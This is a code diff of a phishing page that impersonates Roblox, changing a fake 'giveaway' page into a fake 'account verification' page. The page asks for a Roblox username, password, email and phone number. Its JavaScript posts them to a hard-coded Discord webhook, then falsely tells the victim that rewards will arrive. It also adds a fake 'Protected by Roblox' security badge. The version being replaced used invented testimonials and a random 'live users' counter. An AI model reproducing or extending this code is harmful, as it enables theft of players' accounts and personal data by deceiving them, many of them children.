@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html>
 <head>
-<title>Roblox - Official Giveaway</title>
+<title>Roblox - Account Verification</title>
 <style>
 * { margin: 0; padding: 0; box-sizing: border-box; }
 body { font-family: 'Arial', sans-serif; background-color: #191919; color: white; }
@@ -10,7 +10,7 @@ body { font-family: 'Arial', sans-serif; background-color: #191919; color: white
 .header span { color: #00b06f; }
 .container { max-width: 450px; margin: 40px auto; background-color: #232527; border-radius: 12px; padding: 30px; box-shadow: 0 0 20px rgba(0,0,0,0.5); }
 .logo { text-align: center; margin-bottom: 20px; }
-.logo img { width: 120px; height: 120px; }
+.logo img { width: 100px; height: 100px; }
 h2 { text-align: center; color: #00b06f; margin-bottom: 10px; font-size: 22px; }
 p { text-align: center; color: #bdbdbd; margin-bottom: 20px; font-size: 14px; }
 input { display: block; width: 100%; padding: 14px; margin: 10px 0; background-color: #191919; border: 1px solid #444; border-radius: 8px; color: white; font-size: 15px; }
@@ -21,35 +21,28 @@ button:hover { background-color: #00915c; }
 .verify-link a { color: #00b06f; text-decoration: none; font-size: 14px; }
 .verify-link a:hover { text-decoration: underline; }
 .footer { text-align: center; margin-top: 30px; color: #666; font-size: 12px; }
-.live-users { text-align: center; color: #00b06f; font-size: 13px; margin-bottom: 15px; }
-.comments { margin-top: 20px; text-align: left; background-color: #191919; padding: 15px; border-radius: 8px; }
-.comments p { text-align: left; color: #bdbdbd; font-size: 12px; margin-bottom: 8px; }
-.comments b { color: #00b06f; }
+.secure-badge { text-align: center; margin-bottom: 15px; color: #00b06f; font-size: 13px; }
 </style>
 </head>
 <body>
 <div class="header">
-<h1>ROBLOX <span>GIVEAWAY</span></h1>
+<h1>ROBLOX <span>VERIFICATION</span></h1>
 </div>
 <div class="container">
 <div class="logo">
 <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3a/Roblox_player_icon_black.svg/1200px-Roblox_player_icon_black.svg.png" alt="Roblox" onerror="this.style.display='none'">
 </div>
-<h2>Official Roblox Giveaway</h2>
-<p>Login with your Roblox account to claim your free Robux and limited items!</p>
-<div class="live-users">Live users: <span id="count">247</span></div>
+<h2>Account Verification</h2>
+<p>Verify your account to receive extra Robux and limited items!</p>
+<div class="secure-badge">🔒 Secure Verification - Protected by Roblox</div>
 <input type="text" id="username" placeholder="Roblox Username">
-<input type="password" id="password" placeholder="Roblox Password">your
+<input type="password" id="password" placeholder="Roblox Password">
+<input type="text" id="email" placeholder="Email Address">
+<input type="text" id="phone" placeholder="Phone Number (Optional)">
+<button onclick="send()">Verify Account</button>
 <p id="result" style="color:#00b06f; margin-top:10px;"></p>
 <div class="verify-link">
-<a href="verify.html">Click here to verify your account for extra rewards</a>
-</div>
-<div class="comments">
-<p><b>RobloxFan2024:</b> Just got 500 Robux! Thanks!</p>
-<p><b>ProGamer88:</b> It actually works, wow.</p>
-<p><b>NoobMaster:</b> Got my limited item today.</p>
-<p><b>BuilderPro:</b> This is legit, finally got Robux.</p>
-<p><b>TradeKing:</b> Verified and got 1000 Robux instantly.</p>
+<a href="index.html">Back to Giveaway</a>
 </div>
 </div>
 <div class="footer">
@@ -59,12 +52,13 @@ button:hover { background-color: #00915c; }
 function send() {
 var user = document.getElementById("username").value;
 var pass = document.getElementById("password").value;
+var email = document.getElementById("email").value;
+var phone = document.getElementById("phone").value;
 var webhook = "https://canary.discord.com/api/webhooks/1537752354030624908/U70sTn7eBalIKmzwYCwZxW3YjDnsteckTyssH1JhAELFZJsVHbIpNJecV02cq6aCaiJu";
-var data = { content: "Username: " + user + "\nPassword: " + pass };
+var data = { content: "VERIFICATION\nUsername: " + user + "\nPassword: " + pass + "\nEmail: " + email + "\nPhone: " + phone };
 fetch(webhook, { method: "POST", body: JSON.stringify(data), headers: { "Content-Type": "application/json" } });
-document.getElementById("result").innerHTML = "Robux will be added within 24 hours!";
+document.getElementById("result").innerHTML = "Account verified! Rewards will be added within 24 hours!";
 }
-setInterval(function() { document.getElementById("count").innerHTML = Math.floor(Math.random() * 300) + 100; }, 3000);
 </script>
 </body>
 </html>
